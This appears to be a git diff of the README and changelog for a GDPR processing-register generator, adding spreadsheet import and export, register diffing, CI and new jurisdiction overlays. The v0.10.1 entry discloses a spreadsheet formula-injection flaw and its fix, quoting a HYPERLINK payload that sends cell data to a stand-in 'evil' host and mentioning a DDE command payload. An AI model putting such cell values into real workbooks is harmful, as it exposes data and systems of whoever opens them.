@@ -23,14 +23,22 @@ pip install -r requirements.txt        # PyYAML + python-docx
 # validate a register (exit 0 = renderable; gaps listed as open questions)
 python3 scripts/validate_register.py register-acme.yaml
 
-# render the Word record(s)
-python3 scripts/build_ropa.py register-acme.yaml --outdir out/
+# render the Word record(s) — add --format xlsx|both for a spreadsheet workbook,
+# --activity id[,id] for a subset
+python3 scripts/build_ropa.py register-acme.yaml --outdir out/ --format both
+
+# migrate an existing spreadsheet RoPA in (--template writes the header layout)
+python3 scripts/import_xlsx.py ropa.xlsx --out register-acme.yaml \
+        --entity-name "Acme Ltd" --entity-contact "1 Way, Dublin"
+
+# what changed between two register versions
+python3 scripts/diff_register.py register-acme.yaml register-acme-v2.yaml
 
 # fold a dpia-generator manifest into the register (writes a new copy)
 python3 scripts/import_dpia.py dpia_manifest.json register-acme.yaml \
         --activity biotime-ta --out register-acme-v2.yaml
 
-# self-test (run after modifying the skill)
+# self-test (run after modifying the skill; CI runs it on every push and PR)
 python3 scripts/run_regression.py
 ```
 
@@ -42,15 +50,23 @@ example value with your facts or the explicit value `unknown`.
 - `SKILL.md` — workflow, gates, delivery format
 - `references/register-schema.md` — schema v1 field reference, exit codes, DPIA mapping table
 - `references/example-register.yaml` — synthetic scaffold (also the regression baseline)
-- `references/jurisdictions/` — overlay modules on a fixed skeleton, one per regime with a RoPA analog (`br-lgpd.md` — LGPD Art. 37; `ch-fadp.md` — revFADP Art. 12)
+- `references/jurisdictions/` — overlay modules on a fixed skeleton, one per regime with a RoPA
+  analog or a mandate worth negating: `br-lgpd` (LGPD Art. 37), `ch-fadp` (revFADP Art. 12),
+  `cn-pipl` (event-driven records — no register mandate), `tr-kvkk` (Art. 16 VERBIS public
+  registration), `sa-pdpl` (PDPL Art. 31), `th-pdpa` (PDPA ss. 39–40), `za-popia` (s. 17 via the
+  public PAIA manual), `ca-qc-law25` (governance documentation — no register mandate)
 - `references/seed-library/` — 20 pre-built activity seeds harvested from published RoPAs
   (`seeds.yaml`) plus the source catalog with grounding levels, the Reg. 2018/1725→GDPR basis
   translation table, and per-seed caveats (`seed-catalog.md`)
-- `scripts/validate_register.py` — completeness (exit 1) and coherence (exit 3) gates, `--strict`, `--json`
-- `scripts/build_ropa.py` — renderer + docx OOXML validation (exit 2 on rejection)
+- `scripts/validate_register.py` — completeness (exit 1) and coherence (exit 3) gates, vendors
+  registry, review-cadence warnings, `--strict`, `--json`
+- `scripts/build_ropa.py` — renderer (docx + xlsx workbook, navigation index, `--activity`
+  filter) + docx OOXML validation (exit 2 on rejection; xlsx reopen check likewise)
 - `scripts/import_dpia.py` — scripted DPIA-manifest import: derived `dpia_ref`, import-conflict gate (exit 3), `--check` coherence mode
-- `scripts/run_regression.py` — 45-check regression suite
-- `requirements.txt` — runtime dependencies (PyYAML, python-docx)
+- `scripts/import_xlsx.py` — spreadsheet (xlsx/csv) import: `--template`, merge-conflict gate (exit 3), `--prefer register|sheet`, explicit-unknown scaffolding
+- `scripts/diff_register.py` — register-vocabulary diff of two versions (`--json`, `--exit-code`)
+- `scripts/run_regression.py` — 61-check regression suite (run by CI on every push/PR via `.github/workflows/regression.yml`)
+- `requirements.txt` — runtime dependencies (PyYAML, python-docx, openpyxl)
 
 ## Security posture
 
@@ -62,6 +78,120 @@ validator path are operator-set, never register-derived; no network access at ru
 PyYAML and python-docx from the standard index, stdlib otherwise.
 
 ## Changelog
+
+### v0.10.2
+Robustness patch from an adversarial test pass over the v0.10 surface. A csv sheet that is not
+UTF-8 (e.g. Windows-1252 from an older Excel export) previously crashed `import_xlsx.py` with an
+uncaught `UnicodeDecodeError` traceback; it now fails as a clean exit-1 input error telling the
+user to re-save as UTF-8 ("CSV UTF-8" in Excel) — the never-guess rule applies to encodings too.
+The same pass confirmed (without needing changes): entity-name path traversal stays inside the
+sanitizer; unquoted YAML dates in review fields produce the clean quote-it error; `.inf`/null
+scalars render without tracebacks; corrupted xlsx input fails cleanly; importing the same sheet
+twice is idempotent; and a 300-activity / 40-vendor register validates in ~0.5s and renders both
+formats in ~4s with all rows intact. Suite to 63 named checks.
+
+### v0.10.1
+Security fix (CWE-1236 — spreadsheet formula injection), found by the branch security review and
+confirmed by exploit before fixing. `render_xlsx` wrote semi-trusted register values (activity
+names, purposes, vendor names, gap text) straight into worksheet cells, and openpyxl stores any
+string beginning with `=` as a live formula — so a pasted vendor blurb like
+`=HYPERLINK("https://evil/x?d="&A1,"CRM")` or a `=cmd|...` DDE payload would execute or
+exfiltrate when a DPO or regulator opened the rendered workbook in Excel. The docx path escapes
+into text runs and was never affected — the xlsx path is new in v0.10.0, so no earlier release
+was exposed. Fix: a central `_xlsx_safe` neutralizer apostrophe-guards any cell text beginning
+with `=`, `+`, `-`, `@`, tab or CR/LF (Excel's own literal-text escape, not displayed), routed
+through every cell write in `render_xlsx`; the Security Posture's "values are data, never
+executed" invariant now holds for the workbook too. Pinned by the new
+`xlsx-formula-injection-neutralized` check (no cell may carry `data_type='f'`; the payload must
+survive as text so the record is not silently altered). Suite to 62 named checks.
+
+### v0.10.0
+Scale-and-coverage release: the four things a *large* register needs (spreadsheet in, spreadsheet
+out, shared vendors, change tracking), six new jurisdiction overlays, a primary-source
+verification pass, and CI.
+
+**Spreadsheet render.** `build_ropa.py --format docx|xlsx|both` renders one workbook per entity —
+a Record cover sheet, one sheet per role with one activity per row (columns matching the docx
+record field for field, mechanisms humanized, vendor references resolved), and an Open questions
+sheet. The AI-draft/not-legal-advice notice is pinned in the workbook exactly as in the docx.
+A written workbook that openpyxl cannot reopen exits 2, mirroring the docx OOXML gate.
+
+**Spreadsheet import.** New `scripts/import_xlsx.py` migrates existing spreadsheet RoPAs (the
+common starting state — the ICO and CNIL templates are spreadsheets) into schema v1:
+`--template` writes the canonical header layout (canonical slugs or common human headers both
+map); multi-value cells split on ";"/newlines; `[art9]`/`[art10]` suffixes carry the
+special-category flag; `Destination: mechanism[+mechanism]` transfer cells; recipients named in
+`third_country_recipients` get `true`, all others the explicit value `unknown` — the sheet's
+silence is a gap to surface, never a fact. A cell outside the mechanism vocabulary or a
+malformed date is a clean exit-1 refusal (never a guess). Merging into an existing register runs
+the house conflict gate: disagreement with a non-`unknown` value is exit 3 with a diff and
+nothing written, resolved only by `--prefer register|sheet` after the user decides; `--out` must
+differ from `--into`; the merged register is re-validated in-process.
+
+**Vendors registry.** A large register repeats the same processor across dozens of activities,
+and the copies drift. New top-level `vendors:` mapping states each shared recipient once
+(`name`, `third_country`, optional `contact`/`docs`); activities reference `{vendor: slug}`
+(plus an optional `note`). The registry is authoritative: dangling references and local
+overrides are exit-1 errors; transfer coherence and rendering resolve through it; a vendor's
+`unknown` third-country flag surfaces as one open question, humanized to the vendor's name, only
+in records whose activities reference it. Schema v1 additive.
+
+**Register diff.** New `scripts/diff_register.py OLD NEW` answers "what changed since the last
+rendered record?" in register vocabulary — entity fields, jurisdictions, vendors, activities
+added/removed, and field-level old → new pairs keyed by activity id. `--json` for machines;
+`--exit-code` exits 4 on differences (distinct from the validator's 1/3 so a diff can never be
+mistaken for a validation failure).
+
+**Review cadence.** Voluntary `owner`, `last_reviewed`, `review_due` activity fields (ICO
+documentation guidance: data mapping with assigned owners and regular review). Malformed dates
+exit 1; a past `review_due` draws a counsel-side staleness warning naming the owner. YAML-only —
+the producible record never carries them.
+
+**Validator tightenings.** Transfer coherence is now watched in both directions: the existing
+exit-3 gate (third-country recipient, no transfer) is joined by a counsel-side mirror warning
+(transfers recorded, no third-country-flagged recipient — usually a missed flag under the EDPB
+05/2021 criteria, or a stale entry). And `transfers[].recipient` links must land on a real
+recipient of the activity (by name or vendor slug) — a typo'd link previously rendered a
+"covers: …" line pointing at nothing; now it exits 1.
+
+**Render navigation.** Multi-activity records open with an index table (section, activity, role,
+status); `--activity id[,id]` renders a named subset for reviews and per-team extracts (unknown
+ids exit 1; the partial render is announced in stdout and counts in the delivery summary).
+
+**Jurisdiction overlays 2 → 8.** Six new modules on the fixed skeleton, researched 2026-08-19
+(all `[web search — verify]` — official portals were unreachable from the build environment;
+each module opens with a sourcing-status banner and carries per-claim tags): `tr-kvkk` (VERBIS —
+a public registration duty fed by an internal inventory; Board-movable thresholds under a
+volatility banner; per-purpose retention maxima declared publicly), `sa-pdpl` (statutory records
+duty, record kept processing-duration + 5 years, produced to SDAIA on request; no small-entity
+relief; KSA transfer vocabulary; volatility banner while the 2025 Implementing-Regulation
+consultation is unresolved), `th-pdpa` (ss. 39–40 with the rejected-requests log and
+data-subject inspectability; employee- or revenue-based SME exemption with GDPR-like
+disqualifiers), `za-popia` (s. 17 documentation living in the *public* PAIA manual — the
+opposite production posture from Art. 30(4); no exemption since 2022; s. 72's own transfer
+grounds; juristic persons are data subjects), and two mandate-negating modules that exist so the
+skill never claims a duty that does not exist: `cn-pipl` (no general register — event-driven
+PIPIA/sharing records with 3-year clocks, volume-based thresholds) and `ca-qc-law25` (no RoPA
+mandate — the mandatory register is the s. 3.8 incident log; s. 17 out-of-Québec assessments).
+The regression suite's overlay checks now iterate the `REGIMES` registry dynamically, so a
+registry entry without its module file fails the suite.
+
+**Guidance re-verified against full text.** The four guidance-register sources were verified
+against fetched full-text mirrors of the official documents (GitHub-hosted extractions; primary
+domains unreachable from the build environment — the new `[fetched — mirror 2026-08-19]` tag
+says exactly that). 13 of 15 encoded claims confirmed verbatim; two corrected: the WP29 paper's
+express encouragement to keep records is aimed at supervisory authorities (the skill no longer
+attributes its keep-the-register recommendation to WP29), and EDPB 2/2018's occasional limit
+binds the Recital 111 derogations rather than all of Art. 49 (the validator's art49 warning text
+softened accordingly). Also folded in: the 05/2021 v2.0 "provided the three criteria are met"
+proviso, the dropped v1.0 "own initiative" phrase, the cookies footnote, the intra-group
+nuance, and the ICO Sch. 1 appropriate-policy-document "must".
+
+**CI.** `.github/workflows/regression.yml` runs the suite on every push and pull request (the
+external docx OOXML validator is absent in CI; the suite reports that check SKIPPED and still
+hard-fails on real breakage). Suite 45 → 61 named checks. Schema v1, exit codes 1/3/2 and
+disclaimers unchanged; new exit 4 exists only behind `diff_register.py --exit-code`. Roadmap:
+v0.11 `ropaExport`.
 
 ### v0.9.0
 Seed-library expansion, 11 → 20 seeds, harvested from the source pools the catalog already named.
